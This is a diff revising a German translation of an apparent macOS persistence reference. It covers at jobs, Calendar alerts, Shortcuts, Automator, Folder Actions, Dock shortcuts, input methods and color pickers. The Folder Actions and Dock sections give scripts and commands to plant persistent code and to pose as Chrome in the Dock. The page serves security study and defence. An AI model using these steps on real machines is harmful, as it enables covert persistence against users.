+`at`-Tasks sind dafür vorgesehen, **einmalige Aufgaben zu planen**, die zu bestimmten Zeiten ausgeführt werden. Anders als Cron-Jobs werden `at`-Tasks nach ihrer Ausführung automatisch entfernt. Wichtig ist, dass diese Tasks Systemneustarts überdauern und daher unter bestimmten Bedingungen ein potenzielles Sicherheitsrisiko darstellen.<sup>[[16]](#references)</sup>
 
-Die mitgelieferte `com.apple.atrun.plist` enthält `Disabled = true`, aber launchd verwaltet wirksame Aktivierungs-/Deaktivierungsüberschreibungen separat. Auf dem Testcomputer mit macOS 26.5.2 meldete `launchctl print-disabled system` `com.apple.atrun` trotz dieses mitgelieferten Schlüssels als **aktiviert**. Prüfe den wirksamen Status, bevor du behauptest, dass `at`-Jobs ausgeführt werden:
+Das mitgelieferte `com.apple.atrun.plist` enthält `Disabled = true`, aber launchd verwaltet die tatsächlich wirksamen Aktivierungs- und Deaktivierungsüberschreibungen separat. Auf dem Testrechner mit macOS 26.5.2 meldete `launchctl print-disabled system` `com.apple.atrun` trotz dieses Schlüssels im mitgelieferten Element als **aktiviert**. Prüfe den tatsächlich wirksamen Status, bevor du behauptest, dass `at`-Jobs ausgeführt werden:
 
 ```bash
 launchctl print-disabled system | grep 'com.apple.atrun'
 launchctl print system/com.apple.atrun
 ```
 
-Ein Administrator kann einen deaktivierten `atrun`-Dienst mit `launchctl` aktivieren; das folgende historische Beispiel ändert den Zustand eines Systemdienstes und wurde **nicht** auf dem Forschungs-Mac ausgeführt:
+Ein Administrator kann einen deaktivierten `atrun`-Dienst mit `launchctl` aktivieren; das folgende historische Beispiel ändert den Status eines Systemdienstes und wurde auf dem für die Untersuchung verwendeten Mac **nicht** ausgeführt:
 
 ```bash
 sudo launchctl load -F /System/Library/LaunchDaemons/com.apple.atrun.plist
 ```
 
-Dadurch wird in 1 Stunde eine Datei erstellt:
+Dadurch wird in einer Stunde eine Datei erstellt:
 
 ```bash
 echo "echo 11 > /tmp/at.txt" | at now+1
 ```
 
-Überprüfe die Jobwarteschlange mit `atq:`
+Überprüfe die Job-Warteschlange mit `atq:`
 
 ```shell-session
 sh-3.2# atq
@@ -1027,7 +1027,7 @@ sh-3.2# atq
 22	Wed Apr 28 00:29:00 2021
 ```
 
-Oben sehen wir zwei geplante Jobs. Mit `at -c JOBNUMBER` können wir die Details des Jobs ausgeben.
+Oben sind zwei geplante Jobs zu sehen. Mit `at -c JOBNUMBER` können wir die Details des Jobs ausgeben.
 
 ```shell-session
 sh-3.2# at -c 26
@@ -1074,67 +1074,67 @@ total 32
 -rwx------  1 root  wheel  803 Apr 27 00:46 a0001a019bdcd2
 ```
 
-Der Dateiname enthält die Warteschlange, die Jobnummer und den geplanten Ausführungszeitpunkt. Sehen wir uns zum Beispiel `a0001a019bdcd2` an.
+Der Dateiname enthält die Warteschlange, die Jobnummer und den Zeitpunkt, zu dem der Job ausgeführt werden soll. Sehen wir uns zum Beispiel `a0001a019bdcd2` an.
 
-- `a` – dies ist die Warteschlange
-- `0001a` – Jobnummer in Hexadezimaldarstellung, `0x1a = 26`
-- `019bdcd2` – Zeit in Hexadezimaldarstellung. Sie gibt die seit der Epoch vergangenen Minuten an. `0x019bdcd2` entspricht dezimal `26991826`. Multiplizieren wir diesen Wert mit 60, erhalten wir `1619509560`, also `GMT: 2021. April 27., Tuesday 7:46:00`.
+- `a` - das ist die Warteschlange
+- `0001a` - die Jobnummer in Hexadezimaldarstellung, `0x1a = 26`
+- `019bdcd2` - der Zeitpunkt in Hexadezimaldarstellung. Er gibt die seit der Unix-Epoche vergangenen Minuten an. `0x019bdcd2` entspricht dezimal `26991826`. Multiplizieren wir diesen Wert mit 60, erhalten wir `1619509560`, was `GMT: 2021. April 27., Tuesday 7:46:00` entspricht.
 
-Wenn wir die Jobdatei ausgeben, stellen wir fest, dass sie dieselben Informationen enthält, die wir mit `at -c` erhalten haben.
+Wenn wir die Jobdatei ausgeben, finden wir darin dieselben Informationen, die wir mit `at -c` erhalten haben.
 
-### Kalenderhinweise zum Öffnen von Dateien
+### <span class="translation-source-anchor" id="kalenderhinweise-zum-öffnen-von-dateien"></span><span class="translation-source-anchor" id="calendar-open-file-alerts"></span>Benachrichtigungen zum Öffnen von Dateien in Kalender
 
-- **Schreibziel:** Ein ausführbares App-Bundle oder eine andere Datei, die **bereits** im benutzerdefinierten Kalenderhinweis **Datei öffnen** ausgewählt ist. Zum Erstellen oder Bearbeiten des Hinweises selbst ist Zugriff auf das Kalenderereignis über Calendar oder eine akzeptierte Kalenderdatenquelle erforderlich; durch das Schreiben einer beliebigen Datei wird kein Hinweis erstellt.
-- **Auslöser:** Der geplante Zeitpunkt des Hinweises auf einem Mac, auf dem Calendar das Ereignis verarbeitet. Ein wiederkehrendes Ereignis kann die Aktion wiederholt ausführen. [Apples aktuelle Calendar-Anleitung](https://support.apple.com/guide/calendar/icl1012/mac) bestätigt die Hinweisoption **Benutzerdefiniert → Datei öffnen** in macOS 26.
-- **Ausführungsidentität und Einschränkungen:** Calendar öffnet die ausgewählte Datei für den angemeldeten Benutzer mit der zugehörigen Anwendung. Beim Starten eines App-Bundles kann dessen Code als dieser Benutzer ausgeführt werden, vorbehaltlich Gatekeeper, Quarantäne und weiterer macOS-Prüfungen. Eine einfache Skriptdatei wird möglicherweise nur in einem Editor geöffnet; ihre Erweiterung allein belegt keine Codeausführung.
+- **Schreibziel:** Ein ausführbares App-Bundle oder eine andere Datei, die **bereits** in der benutzerdefinierten Benachrichtigung **Datei öffnen** eines Kalenderereignisses ausgewählt ist. Zum Erstellen oder Bearbeiten der Benachrichtigung selbst ist über Kalender oder eine akzeptierte Kalenderdatenquelle Zugriff auf dieses Kalenderereignis erforderlich; das Schreiben in eine beliebige Datei erstellt keine Benachrichtigung.
+- **Auslöser:** Der geplante Zeitpunkt der Benachrichtigung auf einem Mac, auf dem Kalender das Ereignis verarbeitet. Bei einem wiederkehrenden Ereignis kann die Aktion wiederholt werden. [Apples aktueller Kalenderleitfaden](https://support.apple.com/guide/calendar/icl1012/mac) bestätigt die Benachrichtigungsoption **Eigene → Datei öffnen** unter macOS 26.
+- **Ausführungsidentität und Voraussetzungen:** Kalender öffnet die ausgewählte Datei für den angemeldeten Benutzer über die ihr zugeordnete Anwendung. Beim Starten eines App-Bundles kann dessen Code als dieser Benutzer ausgeführt werden, sofern Gatekeeper, Quarantäne und andere macOS-Prüfungen dies zulassen. Eine einfache Skriptdatei wird möglicherweise nur in einem Editor geöffnet; allein ihre Dateiendung belegt keine Codeausführung.
 
-Um einen Kandidaten sicher zu bewerten, prüfen Sie den Hinweis des Ereignisses in Calendar und die Berechtigungen der ausgewählten Datei. Dieser Weg wurde anhand von Apples Anleitung dokumentiert und **nicht** auf dem Forschungs-Mac getestet, da dies einen aktiven Kalender verändern und das Eintreten eines Desktop-Ereignisses abwarten würde. In einem Wegwerf-Konto kann ein Marker-only-App-Bundle ausgewählt, ein Hinweis „Datei öffnen“ für einen nahen Zeitpunkt festgelegt, der Start bestätigt und anschließend das Ereignis samt App gelöscht werden.
+Um einen möglichen Kandidaten sicher zu beurteilen, prüfen Sie in Kalender die Benachrichtigung des Ereignisses und die Berechtigungen der ausgewählten Datei. Dieser Pfad wurde anhand von Apples Leitfaden dokumentiert und auf dem Forschungs-Mac **nicht** ausgeführt, da ein Test einen aktiven Kalender verändern und das Warten auf ein Desktop-Ereignis erfordern würde. Für einen Test in einem Wegwerfkonto kann ein App-Bundle ausgewählt werden, das lediglich eine Markierung erzeugt. Anschließend lässt sich eine Benachrichtigung „Datei öffnen“ für die nahe Zukunft festlegen, der Start bestätigen und danach das Ereignis samt App löschen.
 
-### Shortcuts-Automationen unter macOS
+### <span class="translation-source-anchor" id="shortcuts-automationen-unter-macos"></span><span class="translation-source-anchor" id="shortcuts-automations-on-macos"></span>Shortcuts-Automatisierungen unter macOS
 
-- **Schreibziel:** Eine ausführbare Datei, auf die eine Aktion eines Kurzbefehls **bereits verweist**, oder ein vorhandener Kurzbefehl, den ein autorisierter Benutzer bearbeiten kann. Eine beliebige `.shortcut`-Datei oder ein Schreibzugriff auf eine undokumentierte Shortcuts-Datenbank ist keine unterstützte Methode zur Registrierung einer Automation.
-- **Auslöser und Identität:** Ein zuvor konfiguriertes, aktiviertes Automationsereignis, etwa eine Tageszeit oder ein App-Ereignis, führt den Kurzbefehl für den angemeldeten Benutzer aus. [Apples aktuelle Anleitung zu Mac-Automationen](https://support.apple.com/guide/shortcuts-mac/add-automations-apdfbdbd7123/mac) führt unterstützte Ereignisse auf, erklärt, wann eine Automation ohne Nachfrage ausgeführt werden kann, und beschreibt das Entfernen eines Auslösers. [Apples Datenschutzanleitung zu Shortcuts](https://support.apple.com/guide/shortcuts-mac/apdfeb05586f/mac) verlangt **Skriptausführung erlauben** für Skriptaktionen; einzelne Aktionen können weiterhin Berechtigungen anfordern.
+- **Schreibziel:** Eine ausführbare Datei, auf die **bereits** eine Aktion eines Kurzbefehls verweist, oder ein vorhandener Kurzbefehl, den ein berechtigter Benutzer bearbeiten kann. Eine beliebige `.shortcut`-Datei oder ein Schreibzugriff auf eine undokumentierte Shortcuts-Datenbank ist keine unterstützte Methode zur Registrierung einer Automatisierung.
+- **Auslöser und Identität:** Ein zuvor konfiguriertes und aktiviertes Automatisierungsereignis, etwa eine Tageszeit oder ein App-Ereignis, ruft den Kurzbefehl für den angemeldeten Benutzer auf. [Apples aktueller Leitfaden zur Automatisierung auf dem Mac](https://support.apple.com/guide/shortcuts-mac/add-automations-apdfbdbd7123/mac) führt unterstützte Ereignisse auf, erklärt, wann eine Automatisierung ohne Nachfrage ausgeführt werden kann, und beschreibt das Entfernen eines Auslösers. Laut [Apples Datenschutzleitfaden für Kurzbefehle](https://support.apple.com/guide/shortcuts-mac/apdfeb05586f/mac) muss für Skriptaktionen **Ausführen von Skripten erlauben** aktiviert sein; einzelne Aktionen können dennoch Berechtigungen anfordern.
 
-Dies ist ein bedingter Schreibzugriff-zu-Ausführung-Pfad **nur dann, wenn die vorhandene Aktion ein beschreibbares Ziel lädt**. Das Erstellen einer neuen Automation über die Benutzeroberfläche verändert aktive Einstellungen und wurde auf dem Forschungs-Mac nicht versucht. In einem Wegwerf-Konto kann ein Besitzer einen Kurzbefehl mit Tageszeit-Auslöser konfigurieren, dessen Skript `/tmp/ht-shortcuts-marker` berührt, die erforderlichen Berechtigungen aktivieren, den Marker nach dem Ereignis überprüfen und anschließend Automation, Kurzbefehl und Marker löschen.
+Dies ist ein bedingter Pfad von Schreibzugriff zu Codeausführung, **aber nur, wenn die bestehende Aktion ein beschreibbares Ziel lädt**. Das Erstellen einer neuen Automatisierung über die Benutzeroberfläche ändert aktive Einstellungen und wurde auf dem Forschungs-Mac nicht versucht. In einem Wegwerfkonto kann der Kontoinhaber einen Kurzbefehl für eine bestimmte Tageszeit konfigurieren, dessen Skript `/tmp/ht-shortcuts-marker` berührt, die erforderlichen Berechtigungen aktivieren und nach dem Ereignis die Markierung überprüfen. Danach kann er die Automatisierung, den Kurzbefehl und die Markierung löschen.
 
-### Automator-Aktionen und Quick Actions
+### <span class="translation-source-anchor" id="automator-aktionen-und-quick-actions"></span><span class="translation-source-anchor" id="automator-actions-and-quick-actions"></span>Automator-Aktionen und Schnellaktionen
 
-- **Schreibziele:** `~/Library/Automator/*.action` (Benutzer) und `/Library/Automator/*.action` (Administrator) für Aktions-Bundles. Ein gespeicherter Quick-Action-Workflow befindet sich üblicherweise unter `~/Library/Services/*.workflow`; prüfen Sie den tatsächlichen Workflow-Pfad, den der Benutzer ausgewählt hat. [Apples Referenz zum Automator-Framework](https://developer.apple.com/documentation/automator) führt die Aktionssuchverzeichnisse auf.
-- **Auslöser:** Automator lädt verfügbare Aktions-Bundles beim Start, aber die Aufgabe einer Aktion wird erst ausgeführt, wenn ein Workflow, der sie verwendet, ausgeführt wird. Eine Quick Action wird ausgeführt, wenn der Benutzer sie im Finder, in Services oder in einem anderen angezeigten Menü auswählt. Ein Folder-Action-Workflow wird ausgeführt, wenn Elemente zu seinem **bereits verknüpften** Ordner hinzugefügt werden; ein Calendar-Alarm-Workflow wird zum Ereigniszeitpunkt ausgeführt. [Apples Workflow-Typen](https://support.apple.com/guide/automator/aut7cac58839/mac) unterscheiden diese Ereignisse. Allein das Schreiben einer Aktion oder eines Workflows verknüpft keinen Ordner und plant kein Kalenderereignis.
-- **Ausführungsidentität und Einschränkungen:** Das Konto, unter dem der Workflow ausgeführt wird; Automator oder die aufrufende App muss die Aktion laden können, und aktuelle Code-Signing- oder Datenschutzprüfungen müssen die Ausführung zulassen. Ein beschreibbares Aktions-Bundle, auf das ein aktiver Workflow bereits verweist, ist ein anderer Fall als die Installation einer neuen Aktion mit anschließendem Warten auf ihre Auswahl.
+- **Schreibziele:** `~/Library/Automator/*.action` (Benutzer) und `/Library/Automator/*.action` (Administrator) für Aktions-Bundles. Ein gespeicherter Schnellaktions-Workflow liegt üblicherweise in `~/Library/Services/*.workflow`; prüfen Sie den tatsächlichen Workflow-Pfad, den der Benutzer ausgewählt hat. [Apples Automator-Framework-Referenz](https://developer.apple.com/documentation/automator) führt die Verzeichnisse auf, in denen nach Aktionen gesucht wird.
+- **Auslöser:** Automator lädt verfügbare Aktions-Bundles beim Start, die Aufgabe einer Aktion wird jedoch erst ausgeführt, wenn ein Workflow läuft, der sie verwendet. Eine Schnellaktion wird ausgeführt, wenn der Benutzer sie im Finder, unter „Dienste“ oder in einem anderen dafür vorgesehenen Menü auswählt. Ein Ordneraktions-Workflow wird ausgeführt, wenn seinem **bereits zugeordneten** Ordner Elemente hinzugefügt werden; ein Kalenderalarm-Workflow wird zum Zeitpunkt seines Ereignisses ausgeführt. [Apples Workflow-Typen](https://support.apple.com/guide/automator/aut7cac58839/mac) unterscheiden zwischen diesen Ereignissen. Das bloße Schreiben einer Aktion oder eines Workflows ordnet weder einem Ordner eine Aktion zu noch plant es ein Kalenderereignis.
+- **Ausführungsidentität und Voraussetzungen:** Das Konto, unter dem der Workflow ausgeführt wird; Automator oder die aufrufende App muss die Aktion laden, und alle aktuell geltenden Prüfungen der Codesignatur oder Datenschutzberechtigungen müssen dies zulassen. Ein beschreibbares Aktions-Bundle, auf das ein aktiver Workflow bereits verweist, ist ein anderer Fall als die Installation einer neuen Aktion und das Warten auf ihre Auswahl.
 
-Die Benutzerverzeichnisse `Automator` und `Services` waren auf dem Test-Mac mit macOS 26.5.2 vorhanden; `/Library/Automator` fehlte. Es wurde kein aktiver Workflow erstellt, verknüpft oder ausgeführt. Verwenden Sie ein Wegwerf-Konto und eine Marker-only-Aktion bzw. einen entsprechenden Workflow, um einen bestimmten Ladepfad zu überprüfen. Der separate Abschnitt [Folder Actions](#folder-actions) behandelt diese Ereignisquelle ausführlicher.
+Die Benutzerverzeichnisse `Automator` und `Services` waren auf dem macOS-26.5.2-Test-Mac vorhanden; `/Library/Automator` fehlte. Es wurde kein aktiver Workflow erstellt, zugeordnet oder ausgeführt. Verwenden Sie ein Wegwerfkonto und eine Aktion beziehungsweise einen Workflow, die lediglich eine Markierung erzeugen, um einen bestimmten Ladepfad zu überprüfen. Der separate Abschnitt [Ordneraktionen](#folder-actions) behandelt diese Ereignisquelle ausführlicher.
 
-### Folder Actions
+### <span class="translation-source-anchor" id="folder-actions"></span>Ordneraktionen
 
-Bericht: [https://theevilbit.github.io/beyond/beyond_0024/](https://theevilbit.github.io/beyond/beyond_0024/)<sup>[[17]](#references)</sup>\
-Bericht: [https://posts.specterops.io/folder-actions-for-persistence-on-macos-8923f222343d](https://posts.specterops.io/folder-actions-for-persistence-on-macos-8923f222343d)<sup>[[18]](#references)</sup>
+Beschreibung: [https://theevilbit.github.io/beyond/beyond_0024/](https://theevilbit.github.io/beyond/beyond_0024/)<sup>[[17]](#references)</sup>\
+Beschreibung: [https://posts.specterops.io/folder-actions-for-persistence-on-macos-8923f222343d](https://posts.specterops.io/folder-actions-for-persistence-on-macos-8923f222343d)<sup>[[18]](#references)</sup>
 
-- Nützlich zum Umgehen der Sandbox: [✅](https://emojipedia.org/check-mark-button)
-  - Sie müssen jedoch `osascript` mit Argumenten aufrufen können, um **`System Events`** zu kontaktieren und Folder Actions konfigurieren zu können.
-- TCC-Bypass: [🟠](https://emojipedia.org/large-orange-circle)
-  - Es verfügt über einige grundlegende TCC-Berechtigungen, etwa für Schreibtisch, Dokumente und Downloads.
+- Nützlich zur Umgehung der Sandbox: [✅](https://emojipedia.org/check-mark-button)
+  - Dafür müssen Sie jedoch `osascript` mit Argumenten aufrufen können, um **`System Events`** zu kontaktieren und Ordneraktionen konfigurieren zu können
+- TCC-Umgehung: [🟠](https://emojipedia.org/large-orange-circle)
+  - Es verfügt über einige grundlegende TCC-Berechtigungen, etwa für Schreibtisch, Dokumente und Downloads
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-14"></span>Speicherort
 
 - **`/Library/Scripts/Folder Action Scripts`**
-  - Root erforderlich
+  - Root-Rechte erforderlich
   - **Auslöser**: Zugriff auf den angegebenen Ordner
 - **`~/Library/Scripts/Folder Action Scripts`**
   - **Auslöser**: Zugriff auf den angegebenen Ordner
 
-#### Beschreibung und Ausnutzung
+#### <span class="translation-source-anchor" id="description--exploitation-10"></span>Beschreibung und Ausnutzung
 
-Folder Actions sind Skripte, die automatisch durch Änderungen in einem Ordner ausgelöst werden, etwa durch das Hinzufügen oder Entfernen von Elementen oder durch andere Aktionen wie das Öffnen oder Ändern der Größe des Ordnerfensters. Diese Aktionen lassen sich für verschiedene Aufgaben verwenden und auf unterschiedliche Weise auslösen, etwa über die Finder-Benutzeroberfläche oder Terminalbefehle.<sup>[[17]](#references)[[18]](#references)</sup>
+Ordneraktionen sind Skripte, die durch Änderungen an einem Ordner automatisch ausgelöst werden, etwa durch das Hinzufügen oder Entfernen von Elementen oder durch andere Aktionen wie das Öffnen oder Ändern der Größe des Ordnerfensters. Diese Aktionen lassen sich für verschiedene Aufgaben nutzen und auf unterschiedliche Weise auslösen, beispielsweise über die Finder-Benutzeroberfläche oder Terminalbefehle.<sup>[[17]](#references)[[18]](#references)</sup>
 
-Zum Einrichten von Folder Actions stehen unter anderem folgende Möglichkeiten zur Verfügung:
+Zum Einrichten von Ordneraktionen stehen Ihnen beispielsweise folgende Möglichkeiten zur Verfügung:
 
-1. Einen Folder-Action-Workflow mit [Automator](https://support.apple.com/guide/automator/welcome/mac) erstellen und als Dienst installieren.
-2. Ein Skript manuell über „Folder Actions Setup“ im Kontextmenü eines Ordners verknüpfen.
-3. Mit OSAScript Apple-Event-Nachrichten an `System Events.app` senden, um Folder Actions programmgesteuert einzurichten.
-   - Diese Methode eignet sich besonders dafür, die Aktion in das System einzubetten und so ein gewisses Maß an Persistenz zu erreichen.
+1. Einen Ordneraktions-Workflow mit [Automator](https://support.apple.com/guide/automator/welcome/mac) erstellen und als Dienst installieren.
+2. Über die Einrichtung von Ordneraktionen im Kontextmenü eines Ordners manuell ein Skript zuordnen.
+3. Mit OSAScript Apple-Event-Nachrichten an `System Events.app` senden, um eine Ordneraktion programmgesteuert einzurichten.
+   - Diese Methode ist besonders nützlich, um die Aktion im System zu verankern und so ein gewisses Maß an Persistenz zu erreichen.
 
-Das folgende Skript zeigt ein Beispiel dafür, was durch eine Folder Action ausgeführt werden kann:
+Das folgende Skript ist ein Beispiel dafür, was durch eine Ordneraktion ausgeführt werden kann:
 
 ```applescript
 // source.js
@@ -1152,7 +1152,7 @@ Um das obige Skript für Folder Actions nutzbar zu machen, kompilieren Sie es mi
 osacompile -l JavaScript -o folder.scpt source.js
 ```
 
-Nachdem das Skript kompiliert wurde, richten Sie Folder Actions ein, indem Sie das folgende Skript ausführen. Dieses Skript aktiviert Folder Actions systemweit und verknüpft das zuvor kompilierte Skript gezielt mit dem Schreibtischordner.
+Nachdem das Skript kompiliert wurde, richten Sie Folder Actions ein, indem Sie das folgende Skript ausführen. Dieses Skript aktiviert Folder Actions systemweit und verknüpft das zuvor kompilierte Skript mit dem Desktop-Ordner.
 
 ```javascript
 // Enabling and attaching Folder Action
@@ -1164,7 +1164,7 @@ se.folderActions.push(fa)
 fa.scripts.push(myScript)
 ```
 
-Führen Sie das Setup-Skript mit folgendem Befehl aus:
+Führe das Setup-Skript wie folgt aus:
 
 ```bash
 osascript -l JavaScript /Users/username/attach.scpt
@@ -1192,48 +1192,48 @@ mkdir -p "$HOME/Library/Scripts/Folder Action Scripts"
 mv /tmp/folder.scpt "$HOME/Library/Scripts/Folder Action Scripts"
 ```
 
-Öffnen Sie anschließend die App `Folder Actions Setup`, wählen Sie den **Ordner aus, den Sie überwachen möchten**, und wählen Sie in Ihrem Fall **`folder.scpt`** (in meinem Fall habe ich ihn output2.scp genannt):
+Öffne dann die App `Folder Actions Setup`, wähle den **Ordner, den du überwachen möchtest**, und wähle in deinem Fall **`folder.scpt`** aus (in meinem Fall habe ich es output2.scp genannt):
 
 <figure><img src="../images/image (39).png" alt="" width="297"><figcaption></figcaption></figure>
 
-Wenn Sie diesen Ordner nun mit **Finder** öffnen, wird Ihr Script ausgeführt.
+Wenn du diesen Ordner jetzt mit dem **Finder** öffnest, wird dein Skript ausgeführt.
 
 Diese Konfiguration wurde im **plist** unter **`~/Library/Preferences/com.apple.FolderActionsDispatcher.plist`** im Base64-Format gespeichert.
 
-Versuchen wir nun, diese Persistence ohne GUI-Zugriff einzurichten:
+Versuchen wir nun, diese Persistenz ohne GUI-Zugriff einzurichten:
 
-1. **Kopieren Sie `~/Library/Preferences/com.apple.FolderActionsDispatcher.plist`** nach `/tmp`, um eine Sicherungskopie zu erstellen:
+1. **Kopiere `~/Library/Preferences/com.apple.FolderActionsDispatcher.plist`** nach `/tmp`, um eine Sicherungskopie anzulegen:
    - `cp ~/Library/Preferences/com.apple.FolderActionsDispatcher.plist /tmp`
-2. **Entfernen** Sie die Folder Actions, die Sie gerade eingerichtet haben:
+2. **Entferne** die Ordneraktionen, die du gerade eingerichtet hast:
 
 <figure><img src="../images/image (40).png" alt=""><figcaption></figcaption></figure>
 
-Nachdem wir nun eine leere Umgebung haben:
+Jetzt haben wir eine leere Umgebung.
 
-3. Kopieren Sie die Sicherungskopie: `cp /tmp/com.apple.FolderActionsDispatcher.plist ~/Library/Preferences/`
-4. Öffnen Sie die App Folder Actions Setup.app, um diese Konfiguration zu übernehmen: `open "/System/Library/CoreServices/Applications/Folder Actions Setup.app/"`
+3. Kopiere die Sicherungsdatei: `cp /tmp/com.apple.FolderActionsDispatcher.plist ~/Library/Preferences/`
+4. Öffne die Folder Actions Setup.app, damit sie diese Konfiguration einliest: `open "/System/Library/CoreServices/Applications/Folder Actions Setup.app/"`
 
 > [!CAUTION]
-> Bei mir hat das nicht funktioniert, aber dies sind die Anweisungen aus dem writeup:(
+> Bei mir hat das allerdings nicht funktioniert, aber das sind die Anweisungen aus dem Bericht :(
 
-### Dock-Verknüpfungen
+### <span class="translation-source-anchor" id="dock-shortcuts"></span>Dock-Verknüpfungen
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0027/](https://theevilbit.github.io/beyond/beyond_0027/)<sup>[[19]](#references)</sup>
+Bericht: [https://theevilbit.github.io/beyond/beyond_0027/](https://theevilbit.github.io/beyond/beyond_0027/)<sup>[[19]](#references)</sup>
 
 - Nützlich, um die Sandbox zu umgehen: [✅](https://emojipedia.org/check-mark-button)
-  - Allerdings muss eine schädliche Anwendung auf dem System installiert sein
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle)
+  - Dafür muss allerdings eine bösartige Anwendung im System installiert sein
+- TCC-Umgehung: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-15"></span>Speicherort
 
 - `~/Library/Preferences/com.apple.dock.plist`
   - **Auslöser**: Wenn der Benutzer im Dock auf die App klickt
 
-#### Beschreibung & Ausnutzung
+#### <span class="translation-source-anchor" id="description--exploitation-11"></span>Beschreibung und Ausnutzung
 
-Alle Apps, die im Dock angezeigt werden, sind im plist **`~/Library/Preferences/com.apple.dock.plist`** angegeben.<sup>[[19]](#references)</sup>
+Alle Anwendungen, die im Dock erscheinen, sind im folgenden plist angegeben: **`~/Library/Preferences/com.apple.dock.plist`**<sup>[[19]](#references)</sup>
 
-Es ist möglich, **eine App hinzuzufügen**, und zwar mit:
+Es ist möglich, **eine Anwendung hinzuzufügen**, und zwar einfach mit:
 
 ```bash
 # Add /System/Applications/Books.app
@@ -1243,7 +1243,7 @@ defaults write com.apple.dock persistent-apps -array-add '<dict><key>tile-data</
 killall Dock
 ```
 
-Mit etwas **social engineering** könntest du **beispielsweise Google Chrome im Dock imitieren** und tatsächlich dein eigenes Skript ausführen:
+Mit etwas **Social Engineering** könntest du **dich beispielsweise im Dock als Google Chrome ausgeben** und tatsächlich dein eigenes Skript ausführen:
 
 ```bash
 #!/bin/sh
@@ -1298,40 +1298,40 @@ defaults write com.apple.dock persistent-apps -array-add '<dict><key>tile-data</
 killall Dock
 ```
 
-### Eingabemethoden
+### <span class="translation-source-anchor" id="input-methods"></span>Eingabemethoden
 
-- **Schreibziel:** Ein codehaltiges Eingabemethoden-App-Bundle, installiert in `~/Library/Input Methods/` (Benutzer) oder `/Library/Input Methods/` (Administrator). Dies unterscheidet sich von Apples Nur-Text-Tastaturzuordnungsdateien `.inputplugin`, die für sich genommen keine Payload mit beliebigem Code sind.
-- **Auslöser:** Der Benutzer fügt die Eingabequelle unter **Systemeinstellungen → Tastatur → Texteingabe** hinzu/aktiviert sie und wählt sie anschließend aus oder verwendet sie. Ein Bundle, das lediglich in das Verzeichnis kopiert wird, beweist nicht, dass macOS es starten wird. [Apples aktuelle Anleitung zu Eingabequellen](https://support.apple.com/guide/mac-help/mchl84525d76/mac) beschreibt das Aktivieren und Wechseln von Quellen; [Apples InputMethodKit-Dokumentation](https://developer.apple.com/documentation/inputmethodkit) behandelt codehaltige Eingabemethoden.
-- **Ausführungsidentität und Voraussetzungen:** Die Methode wird für den angemeldeten Benutzer ausgeführt, vorbehaltlich der Registrierung der Eingabemethode, der Codesignierung und der aktuellen macOS-Sicherheitsprüfungen. Für bereits aktivierte Methoden mit einer beschreibbaren ausführbaren Datei sind ein separater Pfad- und Signatur-Review erforderlich.
+- **Schreibziel:** Ein App-Bundle für eine Eingabemethode mit ausführbarem Code, installiert in `~/Library/Input Methods/` (Benutzer) oder `/Library/Input Methods/` (Administrator). Dies unterscheidet sich von Apples `.inputplugin`-Dateien für die Tastaturbelegung im Klartext, die für sich genommen keine Payload mit beliebigem Code sind.
+- **Auslöser:** Der Benutzer fügt die Eingabequelle unter **Systemeinstellungen → Tastatur → Texteingabe** hinzu bzw. aktiviert sie und wählt oder verwendet sie anschließend. Ein Bundle, das lediglich in das Verzeichnis kopiert wurde, ist kein Beleg dafür, dass macOS es startet. [Apples aktueller Leitfaden zu Eingabequellen](https://support.apple.com/guide/mac-help/mchl84525d76/mac) beschreibt das Aktivieren von und Wechseln zwischen Quellen; [Apples InputMethodKit-Dokumentation](https://developer.apple.com/documentation/inputmethodkit) behandelt Eingabemethoden mit ausführbarem Code.
+- **Ausführungskontext und Voraussetzungen:** Die Methode wird im Kontext des angemeldeten Benutzers ausgeführt, vorbehaltlich der Registrierung der Eingabemethode, der Codesignierung und der aktuellen Sicherheitsprüfungen von macOS. Bei bereits aktivierten Methoden mit einer beschreibbaren ausführbaren Datei müssen Pfad und Signatur gesondert geprüft werden.
 
-Apples [älterer Hinweis zu Eingabemethoden von Drittanbietern](https://developer.apple.com/library/archive/qa/qa1810/_index.html) warnte bereits davor, dass bestimmte Palettenmethoden durch bloßes Kopieren in diese Verzeichnisse nicht einmal unter „Eingabequellen“ erscheinen. Auf dem Research-Mac mit macOS 26.5.2 ist das Benutzerverzeichnis vorhanden, aber es wurde kein Bundle installiert oder aktiviert. Daher handelt es sich um einen dokumentierten bedingten Pfad und nicht um ein lokales Laufzeitergebnis.
+Apples [älterer Hinweis zu Eingabemethoden von Drittanbietern](https://developer.apple.com/library/archive/qa/qa1810/_index.html) warnte bereits davor, dass bestimmte Palette-Eingabemethoden durch bloßes Kopieren in diese Verzeichnisse nicht einmal unter „Eingabequellen“ angezeigt werden. Auf dem für die Untersuchung verwendeten Mac mit macOS 26.5.2 existiert das Benutzerverzeichnis, aber es war kein Bundle installiert oder aktiviert. Daher handelt es sich um einen dokumentierten, an Bedingungen geknüpften Pfad und nicht um ein lokales Laufzeitergebnis.
 
-### Farbwähler
+### <span class="translation-source-anchor" id="farbwähler"></span><span class="translation-source-anchor" id="color-pickers"></span>Farbauswahlwerkzeuge
 
-Ausarbeitung: [https://theevilbit.github.io/beyond/beyond_0017](https://theevilbit.github.io/beyond/beyond_0017/)<sup>[[20]](#references)</sup>
+Ausführliche Beschreibung: [https://theevilbit.github.io/beyond/beyond_0017](https://theevilbit.github.io/beyond/beyond_0017/)<sup>[[20]](#references)</sup>
 
-- Nützlich, um die sandbox zu umgehen: [🟠](https://emojipedia.org/large-orange-circle)
-  - Es muss eine ganz bestimmte Aktion stattfinden
-  - Sie landen in einer anderen sandbox
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle)
+- Nützlich, um eine Sandbox zu umgehen: [🟠](https://emojipedia.org/large-orange-circle)
+  - Eine ganz bestimmte Aktion muss stattfinden
+  - Sie landen in einer anderen Sandbox
+- TCC-Umgehung: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-16"></span>Speicherort
 
 - `/Library/ColorPickers`
-  - Root erforderlich
-  - Auslöser: Farbwähler verwenden
+  - Root-Rechte erforderlich
+  - Auslöser: Das Farbauswahlwerkzeug verwenden
 - `~/Library/ColorPickers`
-  - Auslöser: Farbwähler verwenden
